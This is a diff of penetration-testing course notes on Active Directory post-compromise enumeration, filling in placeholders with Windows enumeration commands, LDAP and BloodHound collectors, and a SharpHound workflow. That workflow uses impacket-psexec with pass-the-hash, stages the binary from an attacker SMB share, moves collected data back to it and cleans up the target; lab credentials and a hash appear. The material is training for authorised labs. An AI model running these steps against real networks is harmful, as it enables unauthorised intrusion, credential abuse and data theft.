@@ -2,14 +2,19 @@
 id: M07-STUDENT-NOTES
 title: M07 Student Notes
 type: student-notes
-status: in-review
-version: "0.9.0"
+status: validated
+version: "1.0.0"
 owner: TCOD
 audience: [student]
 export: include
-last_reviewed: 2026-08-05
+last_reviewed: 2026-08-29
 tags: [active-directory, post-compromise, enumeration, ldap, bloodhound, nxc]
 module: M07
+reviewers:
+  - technical-reviewer
+  - instructional-reviewer
+approved_by: TCOD
+release_date: 2026-08-29
 ---
 
 # M07 — AD Post-Compromise Enumeration
@@ -76,12 +81,22 @@ Ask:
 ### Identity and domain context
 
 ```cmd
+# Shows the current user context.
 whoami
+
+# Shows current user context plus groups, privileges, and security identifiers.
 whoami /all
+
+# Shows the computer hostname.
 hostname
+
+# Shows the Windows domain or workgroup for the current user.
 echo %USERDOMAIN%
+
+# Shows the current username.
 echo %USERNAME%
-echo %LOGONSERVER%
+
+# Shows the local computer name.
 echo %COMPUTERNAME%
 ```
 
@@ -93,10 +108,19 @@ Record the current user, domain or local machine context, hostname, and logon se
 ### System and network context
 
 ```cmd
+# Shows detailed system information, including OS version, patches, uptime, domain/workgroup, and hardware summary.
 systeminfo
+
+# Shows detailed network adapter configuration, including IP addresses, DNS servers, DHCP status, and MAC addresses.
 ipconfig /all
+
+# Shows the local routing table.
 route print
+
+# Shows the ARP cache, mapping nearby IP addresses to MAC addresses.
 arp -a
+
+# Shows active network connections and listening ports with process IDs.
 netstat -ano
 ```
 
@@ -105,10 +129,19 @@ Use this to confirm the host role, interfaces, routes, nearby systems, and liste
 ### Local accounts, groups, shares, and mapped drives
 
 ```cmd
+# Lists local user accounts.
 net user
+
+# Lists local groups.
 net localgroup
+
+# Lists members of the local Administrators group.
 net localgroup administrators
+
+# Lists shared folders and administrative shares on the local computer.
 net share
+
+# Shows mapped network drives and active network connections.
 net use
 ```
 
@@ -117,14 +150,24 @@ Record group and share observations that may become M08 questions. Do not browse
 ### Services, processes, and scheduled tasks
 
 ```cmd
+# Lists running processes.
 tasklist
+
+# Lists running processes and the services hosted inside each process.
 tasklist /svc
+
+# Lists active services.
 sc query
+
+# Lists all services, including stopped services.
 sc query state= all
+
+# Lists services with name, display name, state, startup mode, service account, and executable path.
 wmic service get name,displayname,state,startmode,startname,pathname
 ```
 
 ```cmd
+# Shows scheduled tasks in detailed list format.
 schtasks /query /fo LIST /v
 ```
 
@@ -133,38 +176,55 @@ Services and scheduled tasks help describe the host. They are not permission to 
 ### File-system context
 
 ```cmd
+# Lists the contents of the root of the C: drive.
 dir C:\
+
+# Lists user profile directories.
 dir C:\Users
+
+# Lists contents of the Public user profile.
 dir C:\Users\Public
+
+# Lists contents of the ProgramData directory, commonly used for application-wide data.
 dir C:\ProgramData
 ```
 
 Keep this shallow. You are confirming structure and context, not collecting data.
 
-### Session awareness
-
-The instructor may demonstrate:
-
-```cmd
-query user
-qwinsta
-```
-
-Logged-on-user or session output can change quickly. Treat it as a contextual observation and handoff question, not an instruction to move laterally.
-
 ### PowerShell when available
 
 ```powershell
+# Shows the Windows domain or workgroup for the current user.
 $env:USERDOMAIN
+
+# Shows the current username.
 $env:USERNAME
+
+# Shows the logon server used for the current session.
 $env:LOGONSERVER
+
+# Lists local user accounts.
 Get-LocalUser
+
+# Lists local groups.
 Get-LocalGroup
+
+# Lists members of the local Administrators group.
 Get-LocalGroupMember Administrators
+
+# Lists running processes.
 Get-Process
+
+# Lists services and their status.
 Get-Service
+
+# Lists scheduled tasks.
 Get-ScheduledTask
+
+# Shows IP configuration for network adapters.
 Get-NetIPConfiguration
+
+# Shows current TCP connections and listening ports.
 Get-NetTCPConnection
 ```
 
@@ -269,10 +329,10 @@ impacket-GetUserSPNs <DOMAIN>/<DOMAIN_USER>:'<PASSWORD>' -dc-ip <DC_IP>
 
 `ldapdomaindump` collects readable Active Directory information over LDAP with valid domain credentials. It is useful because it produces static artifacts you can inspect and preserve.
 
-Run the approved course placeholder workflow:
+Run the approved course workflow:
 
 ```text
-<PLACEHOLDER - CODE to RUN ldapdomain dump>
+ldapdomaindump <dc-ip> -u '<domain>\<user>' -p <password>
 ```
 
 Useful options:
@@ -361,14 +421,46 @@ Do not execute the path.
 
 This is the required student collector.
 
-```text
-<PLACEHOLDER - BH-CE-PY CODE HERE>
+```bash
+bloodhound-ce-python -u <username> -p <password> -d <domain> -ns <name-server-ip> -c <collection-method>
 ```
 
-Expected output placeholder:
+Expected output:
 
 ```text
-<PLACEHOLDER - BH-CE-PY OUTPUT>
+INFO: BloodHound.py for BloodHound Community Edition
+INFO: Found AD domain: <domain>
+INFO: Getting TGT for user
+WARNING: Failed to get Kerberos TGT. Falling back to NTLM authentication. Error: [Errno Connection error (<dc-fqdn>:88)] [Errno -2] Name or service not known
+INFO: Connecting to LDAP server: <dc-fqdn>
+INFO: Found 1 domains
+INFO: Found 1 domains in the forest
+INFO: Found 4 computers
+INFO: Connecting to LDAP server: <dc-fqdn>
+INFO: Found 10 users
+INFO: Found 52 groups
+INFO: Found 3 gpos
+INFO: Found 3 ous
+INFO: Found 19 containers
+INFO: Found 0 trusts
+INFO: Starting computer enumeration with 10 workers
+INFO: Querying computer: <host-fqdn>
+INFO: Querying computer: <host-fqdn>
+INFO: Querying computer: <host-fqdn>
+INFO: Querying computer: <host-fqdn>
+INFO: Done in 00M 14S
+```
+
+Output saved in files:
+
+```text
+<timestamp-YYYYMMDDHHMMSS>_computers.json
+<timestamp-YYYYMMDDHHMMSS>_domains.json
+<timestamp-YYYYMMDDHHMMSS>_groups.json
+<timestamp-YYYYMMDDHHMMSS>_users.json
+<timestamp-YYYYMMDDHHMMSS>_containers.json
+<timestamp-YYYYMMDDHHMMSS>_gpos.json
+<timestamp-YYYYMMDDHHMMSS>_ous.json
 ```
 
 > [!warning] Collector compatibility
@@ -380,16 +472,131 @@ Expected output placeholder:
 > [!info]
 > `bloodhound-ce-python` → BloodHound Community Edition / CE-compatible format
 
+The `-ns <name-server-ip>` option tells `bloodhound-ce-python` to use a specific DNS server for name resolution. In the lab, this is usually the domain controller or lab DNS server. This allows domain names such as `<dc-hostname>.<domain>` to resolve correctly during collection.
+
+Alternatively, you can provide the domain controller directly using `-dc` and the domain controller hostname.
+
+General syntax:
+
+```
+bloodhound-ce-python -u <username> -p <password> -d <domain> -dc <dc-hostname>.<domain> -c <collection-method>
+```
+
+For hostname-based `-dc` usage to work reliably, the local `/etc/hosts` file must resolve the domain controller hostname to the correct IP address.
+
+Example `/etc/hosts` syntax:
+
+```
+<dc-ip-address> <dc-hostname>.<domain> <dc-short-hostname>
+```
+
+Example:
+
+```
+10.10.10.10 hermanos-dc.lospollos.local hermanos-dc
+```
+
+#### Manual update `/etc/hosts` for lab name resolution
+
+If students use hostname-based options such as `-dc <dc-hostname>.<domain>`, they must ensure the required lab hostnames resolve locally.
+
+Edit `/etc/hosts`:
+
+```
+sudo nano /etc/hosts
+```
+
+Add entries using the following general syntax:
+
+```
+<ip-address> <fqdn> <short-hostname>
+<ip-address> <fqdn> <short-hostname>
+<ip-address> <fqdn> <short-hostname>
+```
+
+For example:
+
+```
+10.10.10.10 hermanos-dc.lospollos.local hermanos-dc
+10.10.10.20 heisenberg.lospollos.local heisenberg
+10.10.10.30 capncook.lospollos.local capncook
+```
+
+Save the file, then verify resolution:
+
+```
+getent hosts <fqdn>
+getent hosts <short-hostname>
+```
+
+Example:
+
+```
+getent hosts hermanos-dc.lospollos.local
+getent hosts hermanos-dc
+```
+
+#### Alternative approach using `echo` and `tee`
+
+Students can append host entries with `echo` and `tee`.
+
+General syntax:
+
+```
+echo "<ip-address> <fqdn> <short-hostname>" | sudo tee -a /etc/hosts
+```
+
+Example:
+
+```
+echo "10.10.10.10 hermanos-dc.lospollos.local hermanos-dc" | sudo tee -a /etc/hosts
+```
+
+To add multiple entries at once, use a heredoc with `tee`.
+
+General syntax:
+
+```
+cat <<'EOF' | sudo tee -a /etc/hosts
+<ip-address> <fqdn> <short-hostname>
+<ip-address> <fqdn> <short-hostname>
+<ip-address> <fqdn> <short-hostname>
+EOF
+```
+
+Example:
+
+```
+cat <<'EOF' | sudo tee -a /etc/hosts
+10.10.10.10 hermanos-dc.lospollos.local hermanos-dc
+10.10.10.20 heisenberg.lospollos.local heisenberg
+10.10.10.30 capncook.lospollos.local capncook
+EOF
+```
+
+Verify the entries:
+
+```
+getent hosts <fqdn>
+getent hosts <short-hostname>
+```
+
 ### NXC collection
 
 Instructor demonstration only. Use this when you are already using NetExec for LDAP/SMB enumeration and want a fast Linux-side collection path.
 
 ```text
-<PLACEHOLDER - NXC BH COLLECTOR CODE>
+nxc ldap <dc-ip> -u <username> -p <password> --bloodhound -c <collection-method> --dns-server <nameserver-ip>
 ```
 
+Example ourput:
+
 ```text
-<PLACEHOLDER - NXC BH OUTPUT>
+LDAP        10.10.10.10     389    HERMANOS-DC      [*] Windows Server 2022 Build 20348 (name:HERMANOS-DC) (domain:lospollos.local) (signing:None) (channel binding:Never)
+LDAP        10.10.10.10     389    HERMANOS-DC      [+] lospollos.local\w.white:Password1
+LDAP        10.10.10.10     389    HERMANOS-DC      Resolved collection methods: acl, group, session, objectprops, psremote, container, trusts, rdp, dcom, localadmin
+LDAP        10.10.10.10     389    HERMANOS-DC      Done in 0M 14S
+LDAP        10.10.10.10     389    HERMANOS-DC      Compressing output into /home/kali/.nxc/logs/HERMANOS-DC_10.10.10.10_2026-08-29_003531_bloodhound.zip
 ```
 
 ### SharpHound
@@ -398,17 +605,74 @@ Instructor demonstration required. Students may try it only if the instructor ap
 
 SharpHound.exe is practical when collection needs to happen from a Windows domain-joined machine, such as a workstation or jump host.
 
-```text
-<PLACEHOLDER - CREATE FOLDER ON KALI, USE IMPACKET-SMBERVER, PREPARE SHARPHOUND BINARY>
-```
+Navigate to `SharpHound.exe` location on attacker machine, then:
 
 ```text
-<PLACEHOLDER - PSEXEC SHELL, MOUNT SHARE, DOWNLOAD BINARY, EXECUTE, MOV ZIP TO SHARE, CLEANUP>
+sudo impacket-smbserver <sharename> . -smb2support -username <username> -password <password>
 ```
 
-```text
-<PLACEHOLDER - ON KALI UNZIP, SHOW ..>
+In another terminal:
+```bash
+impacket-psexec <username>:<password>@<target-ip>
 ```
+
+Example below uses LAB-03 specific local administrator account on Heisenberg machine with hash authentication:
+```bash
+impacket-psexec administrator@10.10.10.20 -hashes aad3b435b51404eeaad3b435b51404ee:7facdc498ed1680c4fd1448319a8c04f
+```
+
+In PsExec context:
+
+```powershell
+# cd to writable directory
+C:\Windows\system32> cd c:\Users\Public\Downloads
+
+# mount SMB share
+c:\Users\Public\Downloads> net use Z: \\10.10.10.1\share /user:user pass
+
+# copy SharpHound.exe
+c:\Users\Public\Downloads> copy z:\SharpHound.exe c:\Users\Public\Downloads\SharpHound.exe
+
+# execute SharpHound.exe and wait until collection is finished
+c:\Users\Public\Downloads> ./SharpHound.exe
+
+# check content of directory
+c:\Users\Public\Downloads> dir
+
+# move collected zip file to SMB share on attacker machine
+c:\Users\Public\Downloads> move 20260828214421_BloodHound.zip Z:\20260828214421_BloodHound.zip
+
+# cleaup on victim machine
+del SharpHound.exe
+del /q *.bin
+
+# unmount share
+net use Z: /delete
+
+# if the drive is in use, force it
+net use Z: /delete /y
+```
+
+Back on kali, kill `impacket-smbserver` and extract zip file:
+
+```bash
+unzip 20260828214421_BloodHound.zip
+Archive:  20260828214421_BloodHound.zip
+  inflating: 20260828214421_computers.json
+  inflating: 20260828214421_users.json
+  inflating: 20260828214421_groups.json
+  inflating: 20260828214421_containers.json
+  inflating: 20260828214421_domains.json
+  inflating: 20260828214421_gpos.json
+  inflating: 20260828214421_ous.json
+  inflating: 20260828214421_rootcas.json
+  inflating: 20260828214421_aiacas.json
+  inflating: 20260828214421_enterprisecas.json
+  inflating: 20260828214421_ntauthstores.json
+  inflating: 20260828214421_certtemplates.json
+  inflating: 20260828214421_issuancepolicies.json
+```
+
 
 > [!info]
 > SharpHound.exe may be used when BloodHound collection is more practical from a Windows system, such as a domain-joined workstation or jump host. It collects Active Directory relationship data and outputs a ZIP archive that can be imported into BloodHound CE.
